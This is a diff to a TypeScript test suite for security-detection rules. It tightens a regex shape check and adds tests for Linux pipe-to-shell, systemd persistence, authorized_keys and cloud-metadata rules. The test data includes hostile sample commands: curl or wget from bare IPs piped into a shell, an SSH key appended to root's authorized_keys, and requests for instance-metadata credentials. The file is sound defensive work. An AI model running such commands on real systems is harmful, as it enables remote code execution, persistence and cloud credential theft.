@@ -25379,7 +25379,7 @@ function goCaseWords(src: string, probe: string): string[] {
     for (const m of blk.matchAll(/field: "message", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
       const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
       ok(cleaned.length <= 500, `924: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
-      ok(isSafeRegexShape("(?i)" + cleaned),
+      ok(isSafeRegexShape(cleaned),
         `924: "${name}" has a pattern the shape gate accepts, so it is not silently skipped`);
       (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
     }
@@ -25528,7 +25528,7 @@ function goCaseWords(src: string, probe: string): string[] {
     for (const m of blk.matchAll(/field: "message", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
       const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
       ok(cleaned.length <= 500, `925: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
-      ok(isSafeRegexShape("(?i)" + cleaned),
+      ok(isSafeRegexShape(cleaned),
         `925: "${name}" has a pattern the shape gate accepts, so it is not silently skipped`);
       (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
     }
@@ -25630,7 +25630,7 @@ function goCaseWords(src: string, probe: string): string[] {
     for (const m of blk.matchAll(/field: "message", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
       const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
       ok(cleaned.length <= 500, `926: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
-      ok(isSafeRegexShape("(?i)" + cleaned),
+      ok(isSafeRegexShape(cleaned),
         `926: "${name}" has a pattern the shape gate accepts, so it is not silently skipped`);
       (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
     }
@@ -25766,7 +25766,7 @@ function goCaseWords(src: string, probe: string): string[] {
     for (const m of blk.matchAll(/field: "message", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
       const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
       ok(cleaned.length <= 500, `927: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
-      ok(isSafeRegexShape("(?i)" + cleaned),
+      ok(isSafeRegexShape(cleaned),
         `927: "${name}" has a pattern the shape gate accepts, so it is not silently skipped`);
       (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
     }
@@ -25938,7 +25938,7 @@ function goCaseWords(src: string, probe: string): string[] {
     for (const m of blk.matchAll(/field: "message", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
       const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
       ok(cleaned.length <= 500, `928: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
-      ok(isSafeRegexShape("(?i)" + cleaned),
+      ok(isSafeRegexShape(cleaned),
         `928: "${name}" has a pattern the shape gate accepts, so it is not silently skipped`);
       (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
     }
@@ -26069,7 +26069,7 @@ function goCaseWords(src: string, probe: string): string[] {
     for (const m of blk.matchAll(/field: "message", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
       const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
       ok(cleaned.length <= 500, `929: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
-      ok(isSafeRegexShape("(?i)" + cleaned),
+      ok(isSafeRegexShape(cleaned),
         `929: "${name}" has a pattern the shape gate accepts, so it is not silently skipped`);
       (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
     }
@@ -26193,7 +26193,7 @@ function goCaseWords(src: string, probe: string): string[] {
       const ci = /^\(\?i\)/.test(raw);
       const cleaned = raw.replace(/^\(\?[imsx]+\)/i, "");
       ok(cleaned.length <= 500, `930: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
-      ok(isSafeRegexShape("(?i)" + cleaned),
+      ok(isSafeRegexShape(cleaned),
         `930: "${name}" has a pattern the shape gate accepts, so it is not silently skipped`);
       (m[1] ? neg : pos).push(new RegExp(cleaned, ci ? "i" : ""));
     }
@@ -26408,7 +26408,7 @@ function goCaseWords(src: string, probe: string): string[] {
     for (const m of blk.matchAll(/field: "message", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
       const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
       ok(cleaned.length <= 500, `931: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
-      ok(isSafeRegexShape("(?i)" + cleaned),
+      ok(isSafeRegexShape(cleaned),
         `931: "${name}" has a pattern the shape gate accepts, so it is not silently skipped`);
       (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
     }
@@ -26527,7 +26527,7 @@ function goCaseWords(src: string, probe: string): string[] {
       // record perfectly in a scratch test and was REJECTED here — which raises no
       // error: the condition is skipped and the rule ships silently dead. Only the
       // re-probe caught it, still missing the record it was written for.
-      ok(isSafeRegexShape("(?i)" + cleaned),
+      ok(isSafeRegexShape(cleaned),
         `932: "${name}" has a pattern the shape gate ACCEPTS, so it is not silently skipped  [${cleaned.slice(0, 60)}…]`);
       (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
     }
@@ -26657,7 +26657,7 @@ function goCaseWords(src: string, probe: string): string[] {
     for (const m of blk.matchAll(/field: "message", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
       const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
       ok(cleaned.length <= 500, `933: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
-      ok(isSafeRegexShape("(?i)" + cleaned),
+      ok(isSafeRegexShape(cleaned),
         `933: "${name}" has a pattern the shape gate ACCEPTS, so it is not silently skipped  [${cleaned.length} chars]`);
       (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
     }
@@ -26755,6 +26755,137 @@ function goCaseWords(src: string, probe: string): string[] {
   // backup task, and no behavioural case distinguishes the two spellings once fixed.
   ok(task.pos.some((r) => /\^\(\?:\(\?!pare\)\[\^\\n\]\)\{0,\d+\}/.test(r.source)),
     "933: …and the marker must appear BEFORE the parent-process field, anchored at the start of the record");
+}
+
+// ── 934. The Linux server path, and two rules that fired on an instance's own name ─
+//
+// Fourteen real Linux records — auditd EXECVE and PATH, sshd, systemd — probed against
+// the whole library before anything was touched. Most of the ground was covered:
+// sudoers, SUID, LD_PRELOAD, cron, bash-history clearing and root SSH login all fired.
+// What came out of it was one gap nothing owned, two rules firing on routine traffic,
+// and one Linux command raising a Windows alert.
+{
+  // THE SHAPE CHECK MUST BE THE ENGINE'S, not a stricter one. These helpers used to
+  // ask `isSafeRegexShape("(?i)" + cleaned)` — re-adding the inline flag the engine's
+  // `safeRegex` strips before it asks the same question. On this batch's Windows
+  // service rule that disagreed: `(?i)` is itself a `(…)`, so with it prefixed the
+  // pattern opens with THREE consecutive groups — `(?i)`, `((?:^|Event…)`, `(7045|4697)`
+  // — and `REDOS_PATTERNS` rejects `(\([^)]+\)){3,}`. The engine never sees that shape,
+  // the rule compiles, and a probe confirmed it fires on 7045, 4697 and `sc create`.
+  // Eleven assertions across the 92x/93x gates carried the same prefix: all of them
+  // passed, so nothing was mis-cleared, but each was a trap for the next person to
+  // widen one of those rules. They now ask exactly what `safeRegex` asks.
+  const compile934 = (file: string, name: string) => {
+    const src = read(file).replace(/^[ \t]*\/\/[^\n]*$/gm, "");
+    const at = src.indexOf(`name: "${name}"`);
+    ok(at >= 0, `934: the rule "${name}" is in the library`);
+    const blk = src.slice(at, src.indexOf("ruleLogic", at));
+    const pos: RegExp[] = [], neg: RegExp[] = [], raw: string[] = [];
+    for (const m of blk.matchAll(/field: "message", operator: "(not_)?regex", value: "((?:[^"\\]|\\.)*)"/g)) {
+      const cleaned = (JSON.parse('"' + m[2] + '"') as string).replace(/^\(\?[imsx]+\)/i, "");
+      ok(cleaned.length <= 500, `934: "${name}" stays inside the 500-char cap  [${cleaned.length}]`);
+      ok(isSafeRegexShape(cleaned),
+        `934: "${name}" has a pattern the shape gate ACCEPTS, so it is not silently skipped  [${cleaned.length} chars]`);
+      if (!m[1]) raw.push(cleaned);
+      (m[1] ? neg : pos).push(new RegExp(cleaned, "i"));
+    }
+    // `raw` is the pattern AS WRITTEN. Source pins read it rather than `RegExp.source`,
+    // which escapes `/` to `\/` — a pin for `latest/api/token` failed against the very
+    // pattern that contains it, for that reason alone.
+    return { pos, neg, raw, fires: (l: string) => pos.length > 0 && pos.every((r) => r.test(l)) && !neg.some((r) => r.test(l)) };
+  };
+  const pipe = compile934("server/rules/pack09-final-batch-miscellaneous-advanced-detection.ts", "A Script Was Downloaded and Piped Straight Into a Shell");
+  const unit = compile934("server/rules/pack09-final-batch-miscellaneous-advanced-detection.ts", "Systemd Service Persistence on Linux");
+  const winsvc = compile934("server/rules/pack14-batch-88-vpn-and-remote-access-threats.ts", "Windows Service Installed");
+  const akeys = compile934("server/rules/pack02-cloud-security-rules.ts", "SSH Authorized Keys Modified");
+  const imds = compile934("server/rules/pack03-powershell-advanced-attacks.ts", "Cloud Instance Metadata Service (IMDS) Abuse");
+  const ssrf = compile934("server/rules/pack01-gaps-found-by-sweeping-the-library-for-security.ts", "Server-Side Request Forgery (SSRF)");
+
+  // A SCRIPT RUN WITHOUT TOUCHING DISK. Nothing in the library read this: the
+  // download-cradle rules are PowerShell, the curl rule next door is about outbound
+  // upload, and the only other pipe-to-shell reader is scoped inside a crontab line.
+  for (const [line, want, why] of [
+    ['audit: type=EXECVE a0="bash" a1="-c" a2="curl -s http://203.0.113.9/p.sh | bash"', true,
+      "a script fetched over plain HTTP from a bare IP and piped into a shell"],
+    ['wget -qO- http://1.2.3.4/a.sh | sh', true, "…and the wget spelling of it"],
+    ['curl -sL https://203.0.113.9/p.sh | bash', true, "…and HTTPS straight to a bare IP, where no name was ever registered"],
+    // THE RECORDS THE SOURCE CONDITION IS FOR, and why this is not an alert cannon.
+    ['audit: type=EXECVE a0="bash" a1="-c" a2="curl -fsSL https://get.docker.com | sh"', false,
+      "the documented way to install Docker, which is HTTPS to a named domain"],
+    ['curl -sSf https://sh.rustup.rs | sh -s -- -y', false, "…and the Rust toolchain installer, the same shape"],
+    // AND THE RECORDS THE PIPE CONDITION IS FOR.
+    ['curl -s http://repo.corp.example/pkg/app.tar.gz -o /tmp/app.tar.gz', false,
+      "…and a plain fetch to a file, which is most of what curl is used for"],
+    ['curl -s http://10.0.0.8/inventory.txt | grep -c missing', false,
+      "…and a pipe into something that is not a shell, which is the other half of what curl is used for"],
+  ] as Array<[string, boolean, string]>) {
+    ok(pipe.fires(line) === want, `934: the pipe-to-shell rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+
+  // A PACKAGE MANAGER IS NOT THE ATTACKER.
+  for (const [line, want, why] of [
+    ['type=PATH name="/etc/systemd/system/sysupdate.service" nametype=CREATE exe="/usr/bin/tee" comm="tee" auid=1001', true,
+      "a unit file written by hand with tee"],
+    ['type=EXECVE a0="systemctl" a1="enable" a2="--now" a3="sysupdate.service" exe="/usr/bin/systemctl"', true,
+      "…and one being enabled, which is the other half of the same persistence"],
+    ['type=PATH name="/etc/systemd/system/node_exporter.service" nametype=CREATE exe="/usr/bin/dpkg" comm="dpkg" auid=0', false,
+      "a package installing its own unit, which every `apt upgrade` does"],
+  ] as Array<[string, boolean, string]>) {
+    ok(unit.fires(line) === want, `934: the systemd-persistence rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+
+  // A LINUX COMMAND MUST NOT RAISE A WINDOWS ALERT. The rule is titled "Windows Service
+  // Installed (7045)" and described as Windows EventID 7045/4697; it carried a
+  // `systemctl … enable … --now` branch, and the Linux rule above reads that record.
+  ok(!winsvc.fires('type=EXECVE a0="systemctl" a1="enable" a2="--now" a3="sysupdate.service" exe="/usr/bin/systemctl"'),
+    "934: the Windows service rule stays quiet on a Linux systemctl command, which another rule owns");
+  ok(!winsvc.raw.some((r) => /systemctl/i.test(r)),
+    "934: …and `systemctl` is gone from a rule whose every other branch is Windows");
+  for (const [line, why] of [
+    ['EventID=7045 A service was installed in the system. Service Name: evil', "the 7045 event it is named for"],
+    ['Event ID: 4697 A service was installed in the system', "…and its Security-log twin"],
+  ] as Array<[string, string]>) {
+    ok(winsvc.fires(line), `934: …and still fires on ${why}`);
+  }
+
+  // AUTHORIZED_KEYS, in the shape auditd's own file watch writes.
+  for (const [line, want, why] of [
+    ['type=PATH name="/home/jdoe/.ssh/authorized_keys" nametype=NORMAL exe="/usr/bin/vi" comm="vi" auid=1001 key="ssh_keys"', true,
+      "a key file edited by hand, which is the PATH record an audit watch produces"],
+    ['type=EXECVE a0="bash" a1="-c" a2="echo ssh-rsa AAA >> /root/.ssh/authorized_keys"', true,
+      "…and the shell-redirect form, which already worked and must keep working"],
+    ['type=PATH name="/home/deploy/.ssh/authorized_keys" nametype=NORMAL exe="/usr/bin/ansible-playbook" comm="ansible" auid=0', false,
+      "config management deploying a key, which is how keys are meant to arrive"],
+    ['type=PATH name="/home/jdoe/.ssh/authorized_keys" nametype=NORMAL exe="/usr/sbin/sshd" comm="sshd"', false,
+      "…and sshd READING it, which happens on every key-based login on every server"],
+  ] as Array<[string, boolean, string]>) {
+    ok(akeys.fires(line) === want, `934: the authorized-keys rule ${want ? "fires on" : "stays quiet on"} ${why}`);
+  }
+
+  // TWO RULES THAT FIRED ON AN INSTANCE ASKING ITS OWN NAME. One decoy found both.
+  for (const [rule, label] of [[imds, "the IMDS rule"], [ssrf, "the SSRF rule"]] as Array<[typeof imds, string]>) {
+    for (const [line, want, why] of [
+      ['curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/web-role', true,
+        "credentials being read out of the metadata service"],
+      ['curl -X PUT http://169.254.169.254/latest/api/token', true,
+        "…and the IMDSv2 token request that precedes it"],
+      ['curl -H "Metadata-Flavor: Google" http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token', true,
+        "…and the Google equivalent"],
+      ['curl -s http://169.254.169.254/latest/meta-data/instance-id -o /tmp/id', false,
+        "an instance asking its own id, which it does at boot and in every monitoring cycle"],
+      ['cloud-init: curl -s http://169.254.169.254/latest/meta-data/ami-id', false,
+        "…and cloud-init asking which image it booted from"],
+      ['curl -s http://169.254.169.254/latest/meta-data/placement/availability-zone', false,
+        "…and a monitoring agent asking which zone it is in"],
+    ] as Array<[string, boolean, string]>) {
+      ok(rule.fires(line) === want, `934: ${label} ${want ? "fires on" : "stays quiet on"} ${why}`);
+    }
+  }
+  // Pinned in source: neither rule may read the metadata address with no path at all.
+  ok(!imds.raw.some((r) => /\\bcurl\|\\bwget\|Invoke-WebRequest/.test(r)),
+    "934: …and the IMDS rule no longer reads any HTTP client beside the address, with nothing about what it asked for");
+  ok(ssrf.raw.some((r) => /security-credentials\|latest\/api\/token/.test(r)),
+    "934: …and the SSRF rule's metadata branch requires a credential-bearing path, which is what makes it a finding");
 }
 
 console.log("\n═══════════════════════════════════════════════════");
